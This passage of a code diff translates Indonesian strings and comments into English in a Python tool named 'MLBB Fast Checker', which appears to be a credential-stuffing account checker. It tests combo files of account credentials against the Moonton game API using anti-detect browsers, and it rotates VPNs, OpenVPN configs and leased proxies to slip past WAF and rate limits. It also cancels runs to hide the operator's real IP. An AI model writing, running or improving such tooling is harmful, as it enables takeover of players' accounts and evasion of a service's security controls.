+        mult = 1.0   # slow DO / Xeon or oversubscribed host
     elif steal_pct >= 4.0 or t1_js_ms >= 175.0:
         mult = 1.5
     else:
-        mult = 2.5   # EPYC / Ryzen modern
+        mult = 2.5   # modern EPYC / Ryzen
     cap = max(2, int(round(cpus * mult)))
     if _PLAT['is_android']:
         cap = min(cap, 6)
     return max(1, min(24, ram_cap, cap))
 
 async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_tab: bool = True) -> tuple[int, bool, int, str]:
-    """Benchmark Chromium nyata (pure V8+DOM compute tanpa sleep) + Linux steal + anti-OOM DO."""
+    """Real Chromium benchmark (pure V8+DOM compute without sleep) + Linux steal + anti-OOM DO."""
     hw = hw or _detect_vps_hw()
     cpus = max(0.5, float(hw['cpus']))
     avail_mb = float(hw['avail_mb'])
     no_swap = bool(hw.get('no_swap', False))
     if browser is None:
         fallback_n = min(4, max(1, int(hw['hw_max'])))
-        return fallback_n, False, fallback_n, f"Estimasi CPU/RAM: {cpus} vCPU · {avail_mb/1024:.1f} GB RAM -> {fallback_n}w"
+        return fallback_n, False, fallback_n, f"CPU/RAM estimate: {cpus} vCPU · {avail_mb/1024:.1f} GB RAM -> {fallback_n}w"
 
     _WORK_JS = (
         "() => {"
@@ -5627,7 +5627,7 @@ async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_ta
                 except Exception:
                     pass
 
-    # Warmup context & ukur baseline single-context (wall + pure V8/DOM ms)
+    # Warmup context & measure single-context baseline (wall + pure V8/DOM ms)
     t1, t1_js = 0.45, 220.0
     try:
         dt_a, js_a = await _one_probe()
@@ -5675,10 +5675,10 @@ async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_ta
 
     slow_host = t1_js >= 240.0 or last_steal >= 8.0 or no_swap
     headroom_max = min(safe_cap, best_n + (1 if (safe_cap > best_n and slow_host) else (2 if safe_cap > best_n else 0)))
-    # 2-tab hanya bila CPU cepat & RAM cukup longgar
+    # 2-tab only when CPU is fast and RAM has headroom
     two_t = bool(choose_two_tab and best_n <= 4 and t1_js <= 175.0 and last_steal < 4.0 and avail_mb >= 1200)
     steal_str = f" steal:{last_steal:.0f}%" if last_steal >= 1.0 else ""
-    tier = "lambat/oversub" if (t1_js >= 250.0 or last_steal >= 10.0) else ("sedang" if t1_js >= 175.0 else "cepat")
+    tier = "slow/oversub" if (t1_js >= 250.0 or last_steal >= 10.0) else ("medium" if t1_js >= 175.0 else "fast")
     swap_str = " no-swap" if no_swap else ""
     summary = (
         f"Auto Worker: {cpus} vCPU ({tier}, V8:{int(t1_js)}ms{steal_str}) · "
@@ -5690,8 +5690,8 @@ async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_ta
 async def async_main():
     pa = argparse.ArgumentParser(description='MLBB Fast Checker v9.0 VPN — Cross-Platform (Termux/Linux/Windows)')
     pa.add_argument('combo', nargs='?', default='')
-    pa.add_argument('-c', '--combo', dest='combo_flag', type=str, default='', help='Path file combo (alternatif positional combo)')
-    pa.add_argument('-w', '--workers', type=str, default='', help='Jumlah worker (1-30 atau "auto" untuk uji kapasitas VPS)')
+    pa.add_argument('-c', '--combo', dest='combo_flag', type=str, default='', help='Combo file path (alternative positional combo)')
+    pa.add_argument('-w', '--workers', type=str, default='', help='Worker count (1-30 or "auto" to benchmark VPS capacity)')
     pa.add_argument('--headless', dest='headless', action='store_true', default=None)
     pa.add_argument('--no-headless', dest='headless', action='store_false', default=None)
     pa.add_argument('--debug', action='store_true')
@@ -5699,31 +5699,31 @@ async def async_main():
     pa.add_argument('--no-prompt', action='store_true')
     pa.add_argument('--proxy-file', type=str, default='')
     pa.add_argument('--no-proxy', action='store_true', default=False)
-    pa.add_argument('--vpn-cmd', type=str, default='', help='Perintah shell rotasi VPN otomatis saat WAF/RATE')
-    pa.add_argument('--vpn-api-url', type=str, default='', help='URL gateway API proxy ufasproxy (fallback prompt: UFASPROXY_URL)')
-    pa.add_argument('--vpn-api-token', type=str, default='', help='Bearer token gateway ufasproxy (env: UFASPROXY_TOKEN)')
-    pa.add_argument('--vpn-ovpn-dir', type=str, default='', help='Folder berisi file *.ovpn untuk auto-rotate OpenVPN (Windows/Linux)')
-    pa.add_argument('--vpn-ovpn-auth', type=str, default='', help='File auth OpenVPN (2 baris: user & pass; default auto-deteksi auth.txt)')
-    pa.add_argument('--skip-ovpn-test', action='store_true', help='Lewati pre-test .ovpn ke API Moonton di awal')
-    pa.add_argument('--retest-ovpn', action='store_true', help='Paksa uji ulang semua .ovpn (abaikan cache 6 jam)')
-    pa.add_argument('--test-ovpn-only', action='store_true', help='Uji semua file .ovpn ke API Moonton lalu keluar')
-    pa.add_argument('--vpn-wait', action='store_true', help='Pause & tunggu exit IP berubah saat ganti server VPN manual')
-    pa.add_argument('--vpn-waf-threshold', type=int, default=5, help='Jumlah WAF/RATE beruntun sebelum jeda/rotasi VPN')
-    pa.add_argument('--waf-cooldown', type=float, default=25.0, help='Detik jeda cooldown VPN saat WAF threshold tercapai')
-    pa.add_argument('--vpn-rotate-every', type=int, default=0, help='Rotasi/jeda VPN proaktif tiap N akun')
-    pa.add_argument('--no-vpn-ip-check', action='store_true', help='Lewati cek public IP VPN')
+    pa.add_argument('--vpn-cmd', type=str, default='', help='Shell command to auto-rotate VPN on WAF/RATE')
+    pa.add_argument('--vpn-api-url', type=str, default='', help='ufasproxy API proxy gateway URL (fallback prompt: UFASPROXY_URL)')
+    pa.add_argument('--vpn-api-token', type=str, default='', help='ufasproxy gateway bearer token (env: UFASPROXY_TOKEN)')
+    pa.add_argument('--vpn-ovpn-dir', type=str, default='', help='Folder containing *.ovpn files for OpenVPN auto-rotate (Windows/Linux)')
+    pa.add_argument('--vpn-ovpn-auth', type=str, default='', help='OpenVPN auth file (2 lines: user & pass; default auto-detect auth.txt)')
+    pa.add_argument('--skip-ovpn-test', action='store_true', help='Skip initial .ovpn test against Moonton API at startup')
+    pa.add_argument('--retest-ovpn', action='store_true', help='Force re-test all .ovpn files (ignore 6h cache)')
+    pa.add_argument('--test-ovpn-only', action='store_true', help='Test all .ovpn files against Moonton API then exit')
+    pa.add_argument('--vpn-wait', action='store_true', help='Pause & wait for exit IP change during manual VPN switch')
+    pa.add_argument('--vpn-waf-threshold', type=int, default=5, help='Consecutive WAF/RATE count before VPN pause/rotate')
+    pa.add_argument('--waf-cooldown', type=float, default=25.0, help='VPN cooldown seconds when WAF threshold is reached')
+    pa.add_argument('--vpn-rotate-every', type=int, default=0, help='Proactive VPN rotate/pause every N accounts')
+    pa.add_argument('--no-vpn-ip-check', action='store_true', help='Skip VPN public IP check')
     pa.add_argument('--license-key', type=str, default='')
     pa.add_argument('--two-tab', dest='two_tab', action='store_true', default=None)
     pa.add_argument('--no-two-tab', dest='two_tab', action='store_false', default=None)
-    pa.add_argument('--ascii', action='store_true', help='Paksa UI pure ASCII (tanpa Unicode box drawing)')
-    pa.add_argument('--status-json', type=str, default='', help='Tulis snapshot progress & Sistem Pintar periodik ke file JSON')
-    pa.add_argument('--induk-host', type=str, default='', help='Hostname/IP VPS Induk untuk bypass route non-tunnel')
-    pa.add_argument('--rotate-trigger', type=str, default='', help='Path file trigger untuk rotasi VPN jarak jauh')
+    pa.add_argument('--ascii', action='store_true', help='Force pure ASCII UI (no Unicode box drawing)')
+    pa.add_argument('--status-json', type=str, default='', help='Write periodic progress & Smart Controller snapshot to JSON file')
+    pa.add_argument('--induk-host', type=str, default='', help='Induk VPS hostname/IP for non-tunnel bypass route')
+    pa.add_argument('--rotate-trigger', type=str, default='', help='Trigger file path for remote VPN rotation')
     pa.add_argument('--selftest', action='store_true')
     args = pa.parse_args()
     args.combo = args.combo or args.combo_flag
     if args.proxy_file and (args.vpn_api_url or '').strip():
-        pa.error("Pilih salah satu: --proxy-file atau --vpn-api-url")
+        pa.error("Choose only one: --proxy-file or --vpn-api-url")
 
     # Selftest block
     if args.selftest:
@@ -5803,7 +5803,7 @@ async def async_main():
         assert sd_t.should_auto_heal(now_t=161.0)[0]
         _hw = _detect_vps_hw()
         assert _hw['cpus'] > 0 and _hw['total_mb'] > 0
-        # Uji akurat CPU/RAM DO: Xeon lambat (t1_js=310ms) atau steal >=10% dibatasi <=4 worker di 4 vCPU
+        # Accurate DO CPU/RAM guard: slow Xeon (t1_js=310ms) or steal >=10% capped <=4 workers on 4 vCPU
         assert _calc_auto_safe_cap(4.0, 2200.0, 310.0, steal_pct=0.0, no_swap=True) <= 4
         assert _calc_auto_safe_cap(4.0, 8192.0, 120.0, steal_pct=12.0) <= 4
         assert _calc_auto_safe_cap(4.0, 8192.0, 120.0, steal_pct=0.0) == 10
@@ -6087,16 +6087,16 @@ async def async_main():
         if not ovpn_dir_t:
             _d_list = _discover_ovpn_dirs(BASE)
             if len(_d_list) > 1 and _IS_TTY:
-                print(f"  {c(CYAN)}Daftar folder OpenVPN:{W}")
+                print(f"  {c(CYAN)}OpenVPN folder list:{W}")
                 for idx_d, (lbl_d, path_d, cnt_d) in enumerate(_d_list, 1):
                     auth_tag = f" {c(GREEN)}auth✓{W}" if _has_ovpn_auth(path_d) else ""
                     print(f"    {c(WHITE)}[{idx_d}]{W} {lbl_d} {c(GRAY)}({cnt_d} .ovpn){W}{auth_tag}")
-                sel = ask(f"Pilih folder VPN untuk diuji (1-{len(_d_list)} / path)", "1")
+                sel = ask(f"Select VPN folder to test (1-{len(_d_list)} / path)", "1")
                 ovpn_dir_t = _d_list[int(sel) - 1][1] if (sel.isdigit() and 1 <= int(sel) <= len(_d_list)) else _resolve_ovpn_dir_input(sel)
             elif _d_list:
                 ovpn_dir_t = _d_list[0][1]
         if not ovpn_dir_t:
-            p_out(f"{c(RED)}[!] Berikan --vpn-ovpn-dir <folder>{W}")
+            p_out(f"{c(RED)}[!] Provide --vpn-ovpn-dir <folder>{W}")
             return
         vc_t = None
         try:
@@ -6181,7 +6181,7 @@ async def async_main():
         if ovpn_dir:
             _ov_resolved = _resolve_ovpn_dir_input(ovpn_dir)
             avail_ovpn = _count_ovpn_files(_ov_resolved)
-            _folder_info = f"{avail_ovpn} .ovpn siap"
+            _folder_info = f"{avail_ovpn} .ovpn ready"
         else:
             avail_ovpn = sum(cnt for _, _, cnt in ovpn_dirs)
             _folder_info = f"{avail_ovpn} .ovpn · {len(ovpn_dirs)} folder"
@@ -6235,7 +6235,7 @@ async def async_main():
         else:
             auto_workers = False
             workers = max(1, min(30, int(workers_str) if workers_str.isdigit() else rec_w))
-            TWO_TAB = ask_yn("2-tab extra worker? (2 tab/context, lebih cepat)", default='y' if args.two_tab else 'n')
+            TWO_TAB = ask_yn("2-tab extra worker? (2 tabs/context, faster)", default='y' if args.two_tab else 'n')
         HEADLESS = True if args.headless is None else args.headless
         DEBUG = bool(args.debug)
         PROXY_ENABLED = False
@@ -6259,17 +6259,17 @@ async def async_main():
             if not ovpn_dir:
                 _default_gw_url = _gw_env.get('UFASPROXY_URL', '') or ('http://127.0.0.1:8080' if os.path.isfile(os.path.join(BASE, 'server.py')) else '')
                 if ovpn_dirs:
-                    print(f"  {c(GRAY)}Mode VPN: [1] OpenVPN Auto ({avail_ovpn} .ovpn, {len(ovpn_dirs)} folder)  [2] Manual VPN  [3] API Proxy Server (ufasproxy){W}")
-                    v_mode = ask("Pilih mode jaringan (1-3)", "3" if _gw_env.get('UFASPROXY_URL') else "1").strip()
+                    print(f"  {c(GRAY)}VPN Mode: [1] OpenVPN Auto ({avail_ovpn} .ovpn, {len(ovpn_dirs)} folders)  [2] Manual VPN  [3] API Proxy Server (ufasproxy){W}")
+                    v_mode = ask("Select network mode (1-3)", "3" if _gw_env.get('UFASPROXY_URL') else "1").strip()
                 else:
-                    print(f"  {c(GRAY)}Mode VPN: [1] OpenVPN (.ovpn manual)  [2] Manual VPN  [3] API Proxy Server (ufasproxy){W}")
-                    v_mode = ask("Pilih mode jaringan (1-3)", "3" if _default_gw_url else "2").strip()
+                    print(f"  {c(GRAY)}VPN Mode: [1] OpenVPN (.ovpn manual)  [2] Manual VPN  [3] API Proxy Server (ufasproxy){W}")
+                    v_mode = ask("Select network mode (1-3)", "3" if _default_gw_url else "2").strip()
                 if v_mode == "3":
-                    _raw_u = ask("URL gateway ufasproxy (mis. http://IP:8080)", _default_gw_url).strip()
+                    _raw_u = ask("ufasproxy gateway URL (e.g. http://IP:8080)", _default_gw_url).strip()
                     if _raw_u:
                         vpn_api_url = (_raw_u if '://' in _raw_u else f'http://{_raw_u}').rstrip('/')
                         if not vpn_api_token:
-                            vpn_api_token = ask("Bearer token ufasproxy", _gw_env.get('UFASPROXY_TOKEN', '')).strip()
+                            vpn_api_token = ask("ufasproxy Bearer token", _gw_env.get('UFASPROXY_TOKEN', '')).strip()
                         PROXY_ENABLED = True
                     else:
                         vpn_wait = True
@@ -6277,12 +6277,12 @@ async def async_main():
                     vpn_wait = True
                 elif ovpn_dirs:
                     while True:
-                        print(f"  {c(CYAN)}Daftar folder OpenVPN:{W}")
+                        print(f"  {c(CYAN)}OpenVPN folder list:{W}")
                         for idx_d, (lbl_d, path_d, cnt_d) in enumerate(ovpn_dirs, 1):
                             auth_tag = f" {c(GREEN)}auth✓{W}" if _has_ovpn_auth(path_d) else f" {c(GOLD)}(no auth.txt){W}"
                             print(f"    {c(WHITE)}[{idx_d}]{W} {lbl_d} {c(GRAY)}({cnt_d} .ovpn){W}{auth_tag}")
-                        print(f"    {c(GRAY)}[0] Kembali ke Manual VPN{W}")
-                        sel = ask(f"Pilih folder VPN (0-{len(ovpn_dirs)} / path)", "1")
+                        print(f"    {c(GRAY)}[0] Back to Manual VPN{W}")
+                        sel = ask(f"Select VPN folder (0-{len(ovpn_dirs)} / path)", "1")
                         if sel == "0":
                             vpn_wait = True
                             break
@@ -6293,16 +6293,16 @@ async def async_main():
                         if _count_ovpn_files(cand_d) > 0:
                             ovpn_dir = cand_d
                             break
-                        p_out(f"  {c(RED)}[!] Folder tidak ditemukan atau tidak berisi *.ovpn: {sel}{W}")
+                        p_out(f"  {c(RED)}[!] Folder not found or contains no *.ovpn files: {sel}{W}")
                 else:
-                    p_out(f"  {c(GOLD)}[!] Belum ada folder *.ovpn di {shortpath(BASE)} -> isi path folder atau kosong untuk Manual VPN.{W}")
-                    custom_d = ask("Folder .ovpn (kosong = Manual VPN)", "")
+                    p_out(f"  {c(GOLD)}[!] No *.ovpn folder yet in {shortpath(BASE)} -> enter folder path or leave empty for Manual VPN.{W}")
+                    custom_d = ask(".ovpn folder (empty = Manual VPN)", "")
                     if custom_d:
                         cand_d = _resolve_ovpn_dir_input(custom_d)
                         if _count_ovpn_files(cand_d) > 0:
                             ovpn_dir = cand_d
                         else:
-                            p_out(f"  {c(GOLD)}[!] Tidak ada *.ovpn di {custom_d} -> masuk Mode Manual VPN.{W}")
+                            p_out(f"  {c(GOLD)}[!] No *.ovpn files in {custom_d} -> entering Manual VPN Mode.{W}")
                             vpn_wait = True
                     else:
                         vpn_wait = True
@@ -6311,13 +6311,13 @@ async def async_main():
                 skip_ovpn_test = False
                 _pool_sh = os.path.join(BASE, 'vpn_pool.sh')
                 if os.name != 'nt' and os.path.isfile(_pool_sh) and not args.no_prompt:
-                    if ask_yn("Multi-VPN proxy pool? (anti-pause, worker + 50% backup)", default='y'):
+                    if ask_yn("Multi-VPN proxy pool? (anti-pause, workers + 50% backup)", default='y'):
                         _sys_path = os.environ.get('PATH', '') + ':/usr/sbin:/sbin'
                         _miss = [b for b in ('openvpn', 'microsocks', 'iptables', 'ip', 'sysctl', 'flock') if not shutil.which(b, path=_sys_path)]
                         if hasattr(os, 'geteuid') and os.geteuid() != 0:
-                            p_out(f"  {c(GOLD)}[!] Multi-VPN butuh root/sudo -> lanjut OpenVPN tunggal.{W}")
+                            p_out(f"  {c(GOLD)}[!] Multi-VPN requires root/sudo -> continuing with single OpenVPN.{W}")
                         elif _miss:
-                            p_out(f"  {c(GOLD)}[!] Multi-VPN butuh {', '.join(_miss)} (apt-get install -y openvpn microsocks iptables procps util-linux) -> lanjut OpenVPN tunggal.{W}")
+                            p_out(f"  {c(GOLD)}[!] Multi-VPN requires {', '.join(_miss)} (apt-get install -y openvpn microsocks iptables procps util-linux) -> continuing with single OpenVPN.{W}")
                         else:
                             multi_vpn_slots = _calc_multi_vpn_slots(workers)
                             multi_vpn_dir = _resolve_ovpn_dir_input(ovpn_dir)
@@ -6330,7 +6330,7 @@ async def async_main():
 
     NUM_CONTEXTS = workers
 
-    # Load combos & apply per-input folder resume (output/<nama_file_input>/)
+    # Load combos & apply per-input folder resume (output/<input_filename>/)
     if not os.path.isabs(combo_path):
         if os.path.exists(combo_path):
             combo_path = os.path.abspath(combo_path)
@@ -6371,7 +6371,7 @@ async def async_main():
         )
     )
     _w_cfg_str = (
-        f"AUTO (uji CPU/RAM real, {'auto' if auto_two_tab else ('2' if TWO_TAB else '1')}-tab)"
+        f"AUTO (real CPU/RAM benchmark, {'auto' if auto_two_tab else ('2' if TWO_TAB else '1')}-tab)"
         if auto_workers else
         f"{NUM_CONTEXTS} ctx x {2 if TWO_TAB else 1} tab ({NUM_CONTEXTS * (2 if TWO_TAB else 1)} streams)"
     )
@@ -6427,22 +6427,22 @@ async def async_main():
     if not queue:
         stats['status'] = 'DONE'
         _flush_status_json()
-        p_out(f"{c(GREEN)}[*] Semua akun pada file combo sudah selesai diperiksa.{W}")
+        p_out(f"{c(GREEN)}[*] All accounts in the combo file have already been checked.{W}")
         return
 
-    # Inisialisasi DeviceManager
+    # Initialize DeviceManager
     dm = None
     if INFO_OK and DeviceManager:
         try:
             dev_file = DEVICES_FILE if os.path.exists(DEVICES_FILE) else os.path.join(PROJECT_ROOT, 'Base', 'devices.txt')
             dm = DeviceManager(dev_file)
-            p_out(f"{c(GREEN)}[*] Player Info Lookup : AKTIF ({len(dm.devices)} devices){W}")
+            p_out(f"{c(GREEN)}[*] Player Info Lookup : ACTIVE ({len(dm.devices)} devices){W}")
         except Exception as e:
             p_out(f"{c(GOLD)}[!] DeviceManager init note: {e}{W}")
     elif INFO_IMPORT_ERR:
-        p_out(f"{c(GOLD)}[!] Player Info Lookup NONAKTIF ({INFO_IMPORT_ERR}){W}")
+        p_out(f"{c(GOLD)}[!] Player Info Lookup DISABLED ({INFO_IMPORT_ERR}){W}")
 
-    # Pastikan hanya 1 instance browser.py berjalan agar seat CloakBrowser & CPU tidak bentrok
+    # Ensure only 1 instance of browser.py runs so CloakBrowser seats & CPU do not collide
     _inst_lock = None
     aborted_on_errors = False
     interrupted = False
@@ -6463,7 +6463,7 @@ async def async_main():
     _hb_task = None
     _api_hb_task = None
     activate_cloak_license(args.license_key)
-    p_out(f"{c(CYAN)}[*] Menyiapkan engine browser...{W}")
+    p_out(f"{c(CYAN)}[*] Preparing browser engine...{W}")
     browser_ref = [None]
     browser_lock = asyncio.Lock()
     browser_state = {'born_ctx': 0, 'born_chk': 0, 'force_recycle': False, 'active': 0, 'recycling': False, 'last_relaunch': 0.0, 'gate': asyncio.Event(), 'zero_evt': asyncio.Event()}
@@ -6538,8 +6538,8 @@ async def async_main():
             if not skip_ovpn_test:
                 good_ovpns = await vpn_coord.probe_ovpns(use_cache=not bool(args.retest_ovpn))
                 if not good_ovpns:
-                    p_out(f"\n  {c(RED)}{BD}[!] Semua config OpenVPN gagal terhubung ke API Moonton.{W}")
-                    p_out(f"  {c(GRAY)}Eksekusi dibatalkan otomatis untuk melindungi IP asli kamu.{W}\n")
+                    p_out(f"\n  {c(RED)}{BD}[!] All OpenVPN configs failed to reach Moonton API.{W}")
+                    p_out(f"  {c(GRAY)}Execution aborted automatically to protect your real IP.{W}\n")
                     return
             if not await vpn_coord.start_initial_ovpn(stats):
                 return
@@ -6550,7 +6550,7 @@ async def async_main():
         spawn_w = min(NUM_CONTEXTS, max(1, len(queue)))
         start_w = spawn_w
         if auto_workers:
-            p_out(f"{c(CYAN)}[*] Menguji kecepatan CPU & kapasitas RAM VPS (auto worker)...{W}")
+            p_out(f"{c(CYAN)}[*] Benchmarking VPS CPU speed & RAM capacity (auto worker)...{W}")
             _bw, _b2t, _bhmax, _bmsg = await _benchmark_vps_capacity(browser_ref[0], hw=hw_info, choose_two_tab=auto_two_tab)
             start_w = min(_bw, max(1, len(queue)))
             spawn_w = min(max(1, len(queue)), max(start_w, _bhmax))
@@ -6565,7 +6565,7 @@ async def async_main():
             _avail_cfg = _count_ovpn_files(multi_vpn_dir)
             if _avail_cfg > 0:
                 multi_vpn_slots = min(multi_vpn_slots, _avail_cfg)
-            p_out(f"{c(CYAN)}[*] Menyalakan {multi_vpn_slots} tunnel Multi-VPN ({shortpath(multi_vpn_dir)})...{W}")
+            p_out(f"{c(CYAN)}[*] Starting {multi_vpn_slots} Multi-VPN tunnels ({shortpath(multi_vpn_dir)})...{W}")
             multi_vpn_started = True
             _VPNPOOL_CFG.update({'sh': multi_vpn_sh, 'started': True, 'out_file': PROXY_FILE})
             _vp_proc = await asyncio.create_subprocess_exec(
@@ -6577,7 +6577,7 @@ async def async_main():
                 _vp_out, _ = await asyncio.wait_for(_vp_proc.communicate(), timeout=55.0)
             except asyncio.TimeoutError:
                 _kill_pid_tree(_vp_proc.pid)
-                p_out(f"{c(RED)}[!] Timeout menyalakan Multi-VPN pool.{W}")
+                p_out(f"{c(RED)}[!] Timeout starting Multi-VPN pool.{W}")
                 return
             except BaseException:
                 if _vp_proc.returncode is None:
@@ -6587,14 +6587,14 @@ async def async_main():
                 if _vln.strip():
                     p_out(f"  {c(GRAY)}{_vln}{W}")
             if _vp_proc.returncode != 0:
-                p_out(f"{c(RED)}[!] Multi-VPN gagal dinyalakan -> cek nesting=1 / auth.txt / .ovpn.{W}")
+                p_out(f"{c(RED)}[!] Multi-VPN failed to start -> check nesting=1 / auth.txt / .ovpn.{W}")
                 return
         if vpn_api_url:
             need_slots = _calc_multi_vpn_slots(spawn_w)
             lease_timeout = max(195.0, need_slots * 8.0)
             _lease_client = (os.environ.get('INDUK_VPS_ID') or socket.gethostname())[:32]
             _replace_client = bool(os.environ.get('INDUK_VPS_ID'))
-            p_out(f"{c(CYAN)}[*] Menyewa {need_slots} slot VPN dari ufasproxy ({vpn_api_url})...{W}")
+            p_out(f"{c(CYAN)}[*] Leasing {need_slots} VPN slots from ufasproxy ({vpn_api_url})...{W}")
             try:
                 st_l, res_l = await _gw_api_call(
                     vpn_api_url, vpn_api_token, 'POST', '/lease',
@@ -6612,19 +6612,19 @@ async def async_main():
                             NUM_CONTEXTS = workers
                             start_w = min(start_w, spawn_w)
                             lease_timeout = max(195.0, need_slots * 8.0)
-                            p_out(f"{c(GOLD)}[*] Slot gateway tersisa {avail_slots} -> menyesuaikan {spawn_w} worker & {need_slots} slot...{W}")
+                            p_out(f"{c(GOLD)}[*] Gateway slots remaining: {avail_slots} -> adjusting to {spawn_w} workers & {need_slots} slots...{W}")
                             st_l, res_l = await _gw_api_call(
                                 vpn_api_url, vpn_api_token, 'POST', '/lease',
                                 {'count': need_slots, 'ttl_s': 180, 'client': _lease_client, 'replace_client': _replace_client},
                                 timeout_s=lease_timeout,
                             )
             except Exception as e_l:
-                p_out(f"{c(RED)}[!] Gagal menghubungi ufasproxy ({vpn_api_url}): {e_l}{W}")
+                p_out(f"{c(RED)}[!] Failed to contact ufasproxy ({vpn_api_url}): {e_l}{W}")
                 return
             if st_l != 200 or not isinstance(res_l, dict) or not res_l.get('lease_id') or not res_l.get('proxies'):
                 err_l = res_l.get('error', f'HTTP {st_l}') if isinstance(res_l, dict) else f'HTTP {st_l}'
-                hint_l = " (slot penuh / kapasitas habis)" if st_l == 409 else ""
-                p_out(f"{c(RED)}[!] Lease ufasproxy gagal ({st_l}): {err_l}{hint_l}{W}")
+                hint_l = " (slots full / capacity exhausted)" if st_l == 409 else ""
+                p_out(f"{c(RED)}[!] ufasproxy lease failed ({st_l}): {err_l}{hint_l}{W}")
                 return
             api_lease_id = str(res_l['lease_id'])
             leased_raw = [str(x).strip() for x in res_l['proxies'] if str(x).strip()]
@@ -6640,7 +6640,7 @@ async def async_main():
                 'api_lease_id': api_lease_id,
                 'proxy_urls': _proxy_map,
             })
-            p_out(f"{c(GREEN)}[*] Lease {api_lease_id[:8]}.. aktif ({len(leased_raw)} proxy MT-verified) ✓{W}")
+            p_out(f"{c(GREEN)}[*] Lease {api_lease_id[:8]}.. active ({len(leased_raw)} MT-verified proxies) ✓{W}")
 
             async def _api_heartbeat_loop():
                 while _VPNPOOL_CFG.get('api_lease_id') == api_lease_id:
@@ -6675,29 +6675,29 @@ async def async_main():
             raw_p = list(_LEASED_PROXIES_MEM) if vpn_api_url else load_proxies(PROXY_FILE)
             if not raw_p:
                 _empty_msg = (
-                    "Gateway ufasproxy tidak mengembalikan proxy aktif"
-                    if vpn_api_url else f"File proxy kosong atau tidak ditemukan: {PROXY_FILE}"
+                    "ufasproxy gateway returned no active proxies"
+                    if vpn_api_url else f"Proxy file empty or not found: {PROXY_FILE}"
                 )
                 p_out(f"\n  {c(RED)}{BD}[!] {_empty_msg}{W}")
-                p_out(f"  {c(GRAY)}Eksekusi dibatalkan otomatis untuk melindungi IP asli kamu.{W}\n")
+                p_out(f"  {c(GRAY)}Execution aborted automatically to protect your real IP.{W}\n")
                 return
-            p_out(f"{c(CYAN)}[*] Menguji ping proxy ke API Moonton ({len(raw_p)} proxy)...{W}")
+            p_out(f"{c(CYAN)}[*] Testing proxy ping against Moonton API ({len(raw_p)} proxies)...{W}")
             good_proxies = await test_proxies(raw_p, concurrency=16, timeout_s=(8 if vpn_api_url else 0), max_ping_ms=(8000 if vpn_api_url else 0))
             if good_proxies:
                 fast_cap = good_proxies[:max(45, NUM_CONTEXTS * 3)]
-                p_out(f"{c(GREEN)}[*] {len(good_proxies)} proxy berfungsi, pakai {len(fast_cap)} tercepat ✓{W}")
+                p_out(f"{c(GREEN)}[*] {len(good_proxies)} working proxies, using {len(fast_cap)} fastest ✓{W}")
                 live_pool = [p[1] for p in fast_cap]
                 for i in range(NUM_CONTEXTS):
                     proxy_assignments[i] = fast_cap[i % len(fast_cap)][1]
             else:
-                p_out(f"\n  {c(RED)}{BD}[!] Semua proxy gagal diuji.{W}")
+                p_out(f"\n  {c(RED)}{BD}[!] All proxy tests failed.{W}")
                 _fail_hint = (
-                    "Gateway ufasproxy tidak terjangkau atau semua proxy gagal probe MT API."
+                    "ufasproxy gateway unreachable or all proxies failed MT API probe."
                     if vpn_api_url else
-                    "Kuota DataImpulse habis (407 TRAFFIC_EXHAUSTED) atau proxy offline."
+                    "DataImpulse quota exhausted (407 TRAFFIC_EXHAUSTED) or proxies offline."
                 )
-                p_out(f"  {c(GOLD)}Penyebab: {_fail_hint}{W}")
-                p_out(f"  {c(GRAY)}Eksekusi dibatalkan otomatis untuk melindungi IP asli kamu.{W}\n")
+                p_out(f"  {c(GOLD)}Reason: {_fail_hint}{W}")
+                p_out(f"  {c(GRAY)}Execution aborted automatically to protect your real IP.{W}\n")
                 return
 
         _PROXY_FAILS.clear()
@@ -6782,23 +6782,23 @@ async def async_main():
                     _PERF.drop_since_t = 0.0
                     h_tag = info.get('tag', 'SLOW')
                     _last_heal_info = {'cause': h_tag, 'action': 'rotate_vpn', 'cur': round(float(info.get('cur_r', 0.0)), 2), 'peak': round(float(_PERF.session_peak), 2), 'at': time.time()}
-                    _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}SMART VPN: {info.get('reason', h_tag)} -> rotasi VPN{W}")
+                    _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}SMART VPN: {info.get('reason', h_tag)} -> rotating VPN{W}")
                     if not _TUI_ACTIVE:
-                        p_out(f"  {c(GOLD)}[SMART] {info.get('reason', h_tag)} -> rotasi VPN...{W}")
+                        p_out(f"  {c(GOLD)}[SMART] {info.get('reason', h_tag)} -> rotating VPN...{W}")
                     try:
                         await vpn_coord.coordinate(f"slow:{h_tag.lower()}", vpn_coord.epoch, browser_state, stats)
                     except RuntimeError:
                         pass
         _hb_task = asyncio.create_task(_tui_heartbeat())
 
-        # asyncio.Queue: thread-safe, tidak ada race condition saat banyak worker
-        # menarik combo secara bersamaan (tidak seperti shared iterator/next()).
+        # asyncio.Queue: thread-safe, avoids race conditions when multiple workers
+        # pull combos concurrently (unlike a shared iterator/next()).
         for item in queue:
             combo_q.put_nowait(item)
 
         acct_retries = {}
 
-        # Worker wrapper: auto-restart jika worker crash sebelum queue habis / batas wave 1k.
+        # Worker wrapper: auto-restart if worker crashes before queue empties / 1k wave limit.
         async def worker_with_restart(wid: int, p_info, wave_limit: int = 0, wave_idx: int = 0):
             MAX_CONSECUTIVE_FAILS = 10
             fail_count = 0
@@ -6813,7 +6813,7 @@ async def async_main():
                         vpn_coord=vpn_coord,
                     )
                     if combo_q.pending <= 0 or (wave_limit and stats['checked'] >= wave_limit) or (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
-                        break  # selesai wave / semua item selesai
+                        break  # wave finished / all items processed
                     while combo_q.empty() and combo_q.pending > 0 and not (wave_limit and stats['checked'] >= wave_limit) and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
                         await asyncio.sleep(0.5)
                     if combo_q.pending <= 0 or (wave_limit and stats['checked'] >= wave_limit) or (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
@@ -6827,7 +6827,7 @@ async def async_main():
                     if fail_count > MAX_CONSECUTIVE_FAILS:
                         _PERF.mark_worker_dead(wid)
                         if not _TUI_ACTIVE:
-                            p_out(f"{c(RED)}[!] w{wid} crash {MAX_CONSECUTIVE_FAILS}x berturut-turut, dihentikan: {e}{W}")
